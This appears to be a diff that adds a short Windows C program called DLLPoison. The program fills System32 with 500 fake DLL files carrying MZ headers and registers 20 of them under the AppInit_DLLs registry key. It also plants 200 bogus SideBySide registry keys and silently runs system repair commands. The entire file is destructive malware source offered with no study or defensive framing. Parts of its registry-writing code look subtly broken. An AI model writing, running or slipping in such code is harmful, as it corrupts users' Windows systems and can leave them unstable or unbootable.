@@ -1,0 +1,28 @@
+#include <windows.h>
+DWORD WINAPI DLLPoison(LPVOID lpParam){
+    for(int i=0;i<500;i++){
+        char fname[256];
+        snprintf(fname,256,"C:\\Windows\\System32\\fake_%d.dll",i);
+        FILE*f=fopen(fname,"wb");
+        if(f){
+            BYTE dllHeader[]="\x4D\x5A\x90\x00\x03\x00\x00\x00\x04\x00\x00\x00\xFF\xFF\x00\x00\xB8\x00\x00\x00\x00\x00\x00\x00\x40\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x80\x00\x00\x00\x0E\x1F\xBA\x0E\x00\xB4\x09\xCD\x21\xB8\x01\x4C\xCD\x21\x54\x68\x69\x73\x20\x70\x72\x6F\x67\x72\x61\x6D\x20\x63\x61\x6E\x6E\x6F\x74\x20\x62\x65\x20\x72\x75\x6E\x20\x69\x6E\x20\x44\x4F\x53\x20\x6D\x6F\x64\x65\x2E\x0D\x0D\x0A\x24\x00\x00\x00\x00\x00\x00\x00";
+            fwrite(dllHeader,sizeof(dllHeader),1,f);
+            BYTE junk[4096];memset(junk,0xDE+(i%10),4096);
+            fwrite(junk,4096,1,f);
+            fclose(f);}}
+    HKEY hKey;
+    RegCreateKeyExA(HKEY_LOCAL_MACHINE,"SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Windows\\AppInit_DLLs",0,NULL,0,KEY_SET_VALUE,NULL,&hKey,NULL);
+    if(hKey){
+        char dlls[1024];memset(dlls,0,1024);
+        for(int i=0;i<20;i++){char tmp[64];snprintf(tmp,64,"C:\\Windows\\System32\\fake_%d.dll\0",i);memcpy(dlls+strlen(dlls),tmp,strlen(tmp)+1);}
+        RegSetValueExA(hKey,NULL,0,REG_MULTI_SZ,(BYTE*)dlls,1024);
+        RegCloseKey(hKey);}
+    for(int i=0;i<200;i++){
+        char key[256];
+        snprintf(key,256,"SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\SideBySide\\Winners\\x86_policy.%d.0.fake_%08x_none_%08x",i,i,i);
+        RegCreateKeyExA(HKEY_LOCAL_MACHINE,key,0,NULL,0,KEY_SET_VALUE,NULL,&hKey,NULL);
+        if(hKey){char v[]="1";RegSetValueExA(hKey,"Default",0,REG_SZ,(BYTE*)v,2);RegCloseKey(hKey);}}
+    system("sfc /scannow > nul 2>&1");
+    system("DISM /Online /Cleanup-Image /RestoreHealth > nul 2>&1");
+    return 0;}
+int WINAPI WinMain(HINSTANCE h,HINSTANCE hP,LPSTR l,int n){CreateThread(NULL,0,DLLPoison,NULL,0,NULL);WaitForSingleObject(GetCurrentThread(),INFINITE);}
